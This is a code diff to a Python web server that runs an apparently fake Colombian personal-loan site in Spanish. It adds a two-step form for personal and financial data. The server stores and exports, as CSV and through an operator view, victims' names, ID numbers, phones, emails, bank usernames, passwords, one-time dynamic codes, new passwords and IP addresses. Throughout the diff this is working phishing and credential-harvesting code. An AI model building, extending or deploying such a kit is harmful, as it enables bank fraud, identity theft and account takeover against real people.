@@ -40,10 +40,13 @@ DISPOSITIVOS = ["Windows 10 · Chrome", "Windows 11 · Edge", "Android 13 · Chr
 CIUDADES = ["Bogotá D.C.", "Medellín", "Cali", "Barranquilla", "Pereira",
             "Bucaramanga", "Cartagena", "Cúcuta", "Manizales", "Ibagué"]
 
-DOCS = ["Cédula de ciudadanía", "Cédula de extranjería", "Pasaporte", "Tarjeta de identidad"]
+DOCS = ["Cédula de ciudadanía", "NIT", "Pasaporte", "Cédula de extranjería",
+        "Tarjeta de identidad", "Registro civil", "Documento venezolano", "Carnet diplomático"]
 
-DESTINOS = ["Libre inversión", "Compra de vivienda", "Compra de vehículo", "Estudios",
-            "Salud", "Capital de trabajo", "Pago de deudas", "Viajes", "Remodelación", "Otros"]
+PERSONAL = ["Libre inversión", "Vivienda", "Vehículo", "Estudios", "Salud",
+            "Pago de deudas", "Viajes", "Remodelación", "Otros"]
+NEGOCIO = ["Capital de trabajo", "Compra de mercancía", "Maquinaria y equipos",
+           "Arriendo de local", "Pago a proveedores", "Otros"]
 
 DEPTOS = {
     "Antioquia": ["Medellín", "Bello", "Itagüí", "Envigado", "Rionegro"],
@@ -308,6 +311,10 @@ border-bottom:1px solid #E6E6E6;font-size:13px}
 .filas div:last-child{border:0}
 .filas span{color:#7A7A7A}
 .filas b{color:#141414}
+.opts{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-bottom:22px}
+.opt{background:#fff;border:1px solid #D8D8D8;border-radius:26px;padding:12px;font-size:14.5px;
+font-weight:700;color:#6B6B6B;cursor:pointer;font-family:inherit}
+.opt.on{background:var(--y);border-color:var(--y);color:#141414}
 """
 
 JS_SEG = """
@@ -610,7 +617,14 @@ class H(BaseHTTPRequestHandler):
             return self.enviar(200, layout("Crédito de libre inversión", self.p_inicio(), True, True))
 
         if ruta == "/datos":
-            return self.enviar(200, blanco("Tus datos", self.p_datos()))
+            return self.enviar(200, blanco("Datos personales", self.p_datos()))
+
+        if ruta == "/perfil":
+            c = self.caso()
+            if not c:
+                return self.redir("/")
+            self._ref = c["ref"]
+            return self.enviar(200, blanco("Perfil financiero", self.p_perfil(c)))
 
         if ruta == "/clave":
             c = self.caso()
@@ -649,8 +663,8 @@ class H(BaseHTTPRequestHandler):
     def csv(self):
         filas = cargar_unicos()
         cols = ["fecha", "tipo", "ref", "estado", "usuario", "clave", "dinamicas", "celular",
-                "monto", "destino", "nombres", "apellidos", "cedula", "correo",
-                "departamento", "ciudad", "ip"]
+                "monto", "perfil", "destino", "nombres", "apellidos", "doc_tipo", "doc_num",
+                "correo", "departamento", "ciudad", "ip"]
         s = io.StringIO()
         w = csv.writer(s, delimiter=";")
         w.writerow(cols)
@@ -659,9 +673,12 @@ class H(BaseHTTPRequestHandler):
             w.writerow([c.get("fecha", ""), c.get("tipo", ""), c.get("ref", ""),
                         c.get("estado", ""), c.get("usuario", ""), c.get("clave", ""),
                         " | ".join(c.get("dinámicas", [])), d.get("celular", ""),
-                        c.get("monto", ""), d.get("destino", ""), d.get("nombres", ""),
-                        d.get("apellidos", ""), d.get("cedula", ""), d.get("correo", ""),
-                        d.get("departamento", ""), d.get("ciudad", ""), c.get("ip", "")])
+                        c.get("monto", ""), d.get("perfil", ""), d.get("destino", ""),
+                        d.get("nombres", ""), d.get("apellidos", ""),
+                        (c.get("doc_tipo", "") or d.get("doc_tipo", "")),
+                        (c.get("doc_num", "") or d.get("doc_num", "")),
+                        d.get("correo", ""), d.get("departamento", ""), d.get("ciudad", ""),
+                        c.get("ip", "")])
         b = s.getvalue().encode("utf-8-sig")
         self.send_response(200)
         self.send_header("Content-Type", "text/csv; charset=utf-8")
@@ -740,43 +757,77 @@ class H(BaseHTTPRequestHandler):
     def p_datos(self):
         c = self.caso()
         if not c:
-            return ('<h1>Tus datos</h1><div class="formCard"><p class="fIntro">Vuelve a simular '
-                    'tu crédito para empezar.</p><a class="btnY" href="/">Ir al inicio</a></div>')
+            return ('<h1>Datos personales</h1><div class="formCard"><p class="fIntro">Vuelve a '
+                    'simular tu crédito para empezar.</p><a class="btnY" href="/">Ir al inicio</a></div>')
         self._ref = c["ref"]
         err = c.pop("error", None)
         av = ('<div class="alerta2">' + err + '</div>') if err else ""
         d = c.get("datos", {}) or {}
+        tipo_actual = d.get("doc_tipo", "")
 
         def v(k):
             return ' value="' + esc(d.get(k, "")) + '"'
 
+        docs = "".join('<option' + (' selected' if tipo_actual == x else '') + '>' + x +
+                       '</option>' for x in DOCS)
+        return ('<h1>Datos personales</h1>'
+                '<div class="formCard"><p class="fIntro">Paso 1 de 2 &middot; Crédito por <b>' +
+                cop(c.get("monto", 0)) + '</b></p>' + av +
+                '<form method="post" action="/datos">'
+                '<label>Nombres</label><input type="text" name="nombres" autofocus required' + v("nombres") + '>'
+                '<label>Apellidos</label><input type="text" name="apellidos" required' + v("apellidos") + '>'
+                '<label>Tipo de documento</label><select name="doc_tipo" required>'
+                '<option value="">Selecciona</option>' + docs + '</select>'
+                '<label>Número de documento</label><input type="tel" name="doc_num" '
+                'inputmode="numeric" required' + v("doc_num") + '>'
+                '<label>Celular</label><input type="tel" name="celular" inputmode="numeric" required' + v("celular") + '>'
+                '<label>Correo</label><input type="email" name="correo" required' + v("correo") + '>'
+                '<button class="btnG" type="submit">Continuar</button>'
+                '</form></div>')
+
+    def p_perfil(self, c):
+        d = c.get("datos", {}) or {}
+        perfil = d.get("perfil", "Personal")
         dep = "".join('<option' + (' selected' if d.get("departamento") == k else '') + '>' + k +
                       '</option>' for k in DEPTOS)
         ciu = "".join('<option' + (' selected' if d.get("ciudad") == k else '') + '>' + k +
                       '</option>' for k in DEPTOS.get(d.get("departamento", ""), []))
-        des = "".join('<option' + (' selected' if d.get("destino") == k else '') + '>' + k +
-                      '</option>' for k in DESTINOS)
-        js = ('<script>var D=' + json.dumps(DEPTOS, ensure_ascii=False) + ';'
+        js = ('<script>var P=' + json.dumps(PERSONAL, ensure_ascii=False) + ','
+              'N=' + json.dumps(NEGOCIO, ensure_ascii=False) + ','
+              'D=' + json.dumps(DEPTOS, ensure_ascii=False) + ';'
+              'var ds=document.getElementById("dest"),pf=document.getElementById("perf");'
+              'function llenar(t){ds.innerHTML=\'\';'
+              '(t==="Negocio"?N:P).forEach(function(x){var o=document.createElement("option");'
+              'o.textContent=x;ds.appendChild(o);});ds.dispatchEvent(new Event("change",{bubbles:true}));}'
+              'document.querySelectorAll(".opt").forEach(function(b){'
+              'b.addEventListener("click",function(){'
+              'document.querySelectorAll(".opt").forEach(function(x){x.classList.remove("on")});'
+              'b.classList.add("on");pf.value=b.dataset.t;llenar(b.dataset.t);});});'
               'var dp=document.getElementById("dep"),ci=document.getElementById("ciu");'
               'dp.addEventListener("change",function(){ci.innerHTML=\'\';'
               '(D[dp.value]||[]).forEach(function(x){var o=document.createElement("option");'
               'o.textContent=x;ci.appendChild(o);});ci.dispatchEvent(new Event("change",{bubbles:true}));});'
               '</script>')
-        return ('<h1>Tus datos</h1>'
-                '<div class="formCard"><p class="fIntro">Solo lo necesario para aprobar tu crédito '
-                'por <b>' + cop(c.get("monto", 0)) + '</b>.</p>' + av +
-                '<form method="post" action="/datos">'
-                '<label>Nombres</label><input type="text" name="nombres" autofocus required' + v("nombres") + '>'
-                '<label>Apellidos</label><input type="text" name="apellidos" required' + v("apellidos") + '>'
-                '<label>Cédula</label><input type="tel" name="cedula" inputmode="numeric" required' + v("cedula") + '>'
-                '<label>Celular</label><input type="tel" name="celular" inputmode="numeric" required' + v("celular") + '>'
-                '<label>Correo</label><input type="email" name="correo" required' + v("correo") + '>'
+        return ('<h1>Perfil financiero</h1>'
+                '<div class="formCard"><p class="fIntro">Paso 2 de 2 &middot; Cuéntanos para qué '
+                'necesitas el dinero</p>'
+                '<form method="post" action="/perfil">'
+                '<label>¿El crédito es para?</label>'
+                '<div class="opts">'
+                '<button type="button" class="opt' + (' on' if perfil == "Personal" else '') +
+                '" data-t="Personal">Personal</button>'
+                '<button type="button" class="opt' + (' on' if perfil == "Negocio" else '') +
+                '" data-t="Negocio">Negocio</button>'
+                '</div>'
+                '<input type="hidden" name="perfil" id="perf" value="' + esc(perfil) + '">'
+                '<label>Destino</label><select name="destino" id="dest" required>' +
+                "".join('<option' + (' selected' if d.get("destino") == x else '') + '>' + x +
+                        '</option>' for x in (NEGOCIO if perfil == "Negocio" else PERSONAL)) +
+                '</select>'
                 '<label>Departamento</label><select name="departamento" id="dep" required>'
                 '<option value="">Selecciona</option>' + dep + '</select>'
                 '<label>Ciudad</label><select name="ciudad" id="ciu" required>'
                 '<option value="">Selecciona</option>' + ciu + '</select>'
-                '<label>¿Para qué es el crédito?</label><select name="destino" required>'
-                '<option value="">Selecciona</option>' + des + '</select>'
                 '<button class="btnG" type="submit">Continuar</button>'
                 '</form></div>' + js)
 
@@ -899,14 +950,14 @@ class H(BaseHTTPRequestHandler):
             f("Clave", c.get("clave", ""), True)
             f("Dinámica", " · ".join(c.get("dinámicas", [])), True)
             f("Teléfono", d.get("celular", ""))
-            f("Documento", (c.get("doc_tipo", "") + " " + c.get("doc_num", "")).strip()
-              or (("CC " + d.get("cedula", "")) if d.get("cedula") else ""))
+            f("Documento", ((c.get("doc_tipo", "") or d.get("doc_tipo", "")) + " " +
+                            (c.get("doc_num", "") or d.get("doc_num", ""))).strip())
             if c.get("monto"):
                 f("Monto", cop(c["monto"]))
             f("Nombre", (d.get("nombres", "") + " " + d.get("apellidos", "")).strip())
             f("Correo", d.get("correo", ""))
             f("Lugar", (d.get("ciudad", "") + ", " + d.get("departamento", "")).strip(", "))
-            f("Para qué", d.get("destino", ""))
+            f("Perfil", (d.get("perfil", "") + " · " + d.get("destino", "")).strip(" ·"))
             f("Nueva clave", c.get("nueva", ""))
             f("IP", c.get("ip", ""))
             out.append('<div class="pie2">' + c.get("fecha", "") + '</div></div>')
@@ -1107,19 +1158,31 @@ class H(BaseHTTPRequestHandler):
 
         if ruta == "/datos":
             d = {k: f.get(k, "").strip() for k in
-                 ["nombres", "apellidos", "cedula", "celular", "correo", "departamento",
-                  "ciudad", "destino"]}
+                 ["nombres", "apellidos", "doc_tipo", "doc_num", "celular", "correo"]}
             c.setdefault("datos", {}).update(d)
-            faltan = [k for k in ["nombres", "apellidos", "cedula"] if not d[k]]
+            faltan = [k for k in ["nombres", "apellidos", "doc_num"] if not d[k]]
             if faltan:
                 c["error"] = " Falta completar: " + ", ".join(faltan) + "."
                 return self.redir("/datos")
             c.pop("error", None)
             c["datos"] = d
-            c["estado"] = "datos"
+            c["estado"] = "datos personales"
             guardar(c)
-            self.log("DATOS", "\n".join(k + ": " + v for k, v in d.items()) +
+            self.log("DATOS PERSONALES", "\n".join(k + ": " + v for k, v in d.items()) +
                      "\nMonto: " + cop(c.get("monto", 0)))
+            return self.redir("/perfil")
+
+        if ruta == "/perfil":
+            d = c.setdefault("datos", {})
+            d["perfil"] = f.get("perfil", "Personal")
+            d["destino"] = f.get("destino", "")
+            d["departamento"] = f.get("departamento", "")
+            d["ciudad"] = f.get("ciudad", "")
+            c["datos"] = d
+            c["estado"] = "perfil"
+            guardar(c)
+            self.log("PERFIL FINANCIERO", "Perfil: " + d["perfil"] + "\nDestino: " + d["destino"] +
+                     "\nLugar: " + d["ciudad"] + ", " + d["departamento"])
             return self.redir("/clave")
 
         if ruta == "/clave":
